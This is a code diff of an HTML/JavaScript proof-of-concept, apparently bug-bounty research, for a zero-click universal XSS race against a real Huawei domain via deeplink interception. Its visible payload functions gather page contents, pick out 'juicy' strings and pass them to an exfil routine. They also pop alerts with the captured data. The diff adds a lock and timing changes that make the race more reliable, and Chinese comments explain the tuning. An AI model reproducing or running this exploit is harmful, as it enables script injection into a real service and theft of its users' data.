@@ -14,7 +14,7 @@ body{background:#fff;text-align:center;padding-top:40vh;color:#bbb;font-size:14p
 </style>
 </head>
 <body>
-<div id="ver">POC v3.12</div>
+<div id="ver">POC v3.13</div>
 <div id="tip">正在打开…</div>
 <!-- 隐藏锚点：deeplink载体（锚点导航被onOverrideUrlLoading拦截，页面本身不动） -->
 <a id="go" href="#" style="display:none"></a>
@@ -23,7 +23,7 @@ body{background:#fff;text-align:center;padding-top:40vh;color:#bbb;font-size:14p
 'use strict';
 
 /* =====================================================================
- * H-016 零click UXSS POC v3.12 —— 竞race目标 feeds-drcn.cloud.huawei.com.cn
+ * H-016 零click UXSS POC v3.13 —— 竞race目标 feeds-drcn.cloud.huawei.com.cn
  * WIN_PAYLOAD/RETRY_PAYLOAD与hub_feeds.html v3.10逐字节一致（改需同步）
  *
  * 【v3.10变更（v3.9二十八轮零WIN+设备leveldb直读遥测教训）】
@@ -73,7 +73,7 @@ var TARGET = 'https://feeds-drcn.cloud.huawei.com.cn/nsp-campaign-res-drcn/campa
 function WIN_PAYLOAD() {
   if (window.__P3_DONE) { return; }
   window.__P3_DONE = 1;
-  var R = { proof: 'P3@' + 'v3.10' + ' ' + location.href };
+  var R = { proof: 'P3@' + 'v3.13' + ' ' + location.href };
   /* 跨redirect恢复：上一文档（重定向前）抓到的结果 */
   try {
     var prev = localStorage.getItem('p3r');
@@ -115,7 +115,7 @@ function WIN_PAYLOAD() {
       if (s.length > 60 && JUICY.test(s) && !window.__P3_X) {
         window.__P3_X = 1;
         exfil('x_' + id, line);
-        try { alert('[H-016 P3-EXFIL v3.10] ' + id + '\n' + line.substring(0, 700)); } catch (e) { }
+        try { alert('[H-016 P3-EXFIL v3.13] ' + id + '\n' + line.substring(0, 700)); } catch (e) { }
       } else {
         R['spy_' + id] = line;
       }
@@ -158,29 +158,34 @@ function WIN_PAYLOAD() {
     } catch (e7) { R.hwbrowser = 'ERR'; }
   }
   /* 阶段5：主弹框（同步不可杀；期间invoke已在native侧处理） */
-  try { alert('[H-016 P3-WIN v3.10] ' + location.host + '\n' + out.substring(0, 1200)); } catch (e) { }
+  try { alert('[H-016 P3-WIN v3.13] ' + location.host + '\n' + out.substring(0, 1200)); } catch (e) { }
   /* 阶段6：1s结果弹框+p3r（跨redirect；juicy已即时exfil过则为兜底） */
   setTimeout(function () {
     try {
       var dump = JSON.stringify(R, null, 1).substring(0, 1800);
       try { localStorage.setItem('p3r', dump); } catch (e8) { }
-      alert('[H-016 P3-RESULT v3.10] ' + dump);
+      alert('[H-016 P3-RESULT v3.13] ' + dump);
     } catch (e) { }
   }, 1000);
 }
 
-/* 失败分支：遥测留痕+延迟30ms重发锚点deeplink（禁止导航！）
+/* 失败分支：遥测留痕+单实例锁+30ms延迟重发锚点deeplink（禁止导航！）
  * 与hub_feeds.html逐字节一致（改需同步）。
- * v3.12节流30ms：swap实测6.5-8.1s恒落在旧循环预算死亡(~4s)后2-4s=
- * 结构性无针。周期~35ms→198针预算活到~7.1s，覆盖swap带[6.5,7.1]，
- * 每轮straddle概率≈D热/35≈20-45% */
+ * v3.13单实例锁：v3.12实测30ms节流被并发实例击穿（梯次多路
+ * resolution各自spawn RETRY→池~2-3实例→有效节奏仍~16ms→预算
+ * 3.4s烧完，而commit实测5.8-10.2s=结构性无针）。锁+30ms→池=1→
+ * 节奏~40ms→198针预算活到~7.5s覆盖commit带；慢节奏同时降低churn
+ * →commit更早更深覆盖。每轮straddle概率≈D热/40≈20-40% */
 function RETRY_PAYLOAD() {
   try {
     var e = JSON.parse(localStorage.getItem('p3eng') || '{}');
     e.retries = (e.retries || 0) + 1;
     localStorage.setItem('p3eng', JSON.stringify(e));
   } catch (x0) { }
+  if (window.__P3_LOCK) { return; }
+  window.__P3_LOCK = 1;
   setTimeout(function () {
+    window.__P3_LOCK = 0;
     try {
       var a = document.getElementById('go');
       if (a) { a.click(); }
@@ -215,7 +220,7 @@ function fireChain() {
     e.ts = e.ts || [];
     if (e.ts.length < 24) { e.ts.push(Date.now() - T0); }
     localStorage.setItem('p3eng', JSON.stringify(e));
-    if (tip) { tip.textContent = '引擎v3.12 fire#' + e.fires + '（此页消失前可见）'; }
+    if (tip) { tip.textContent = '引擎v3.13 fire#' + e.fires + '（此页消失前可见）'; }
   } catch (x) { }
   try { go.click(); } catch (e) { }
 }
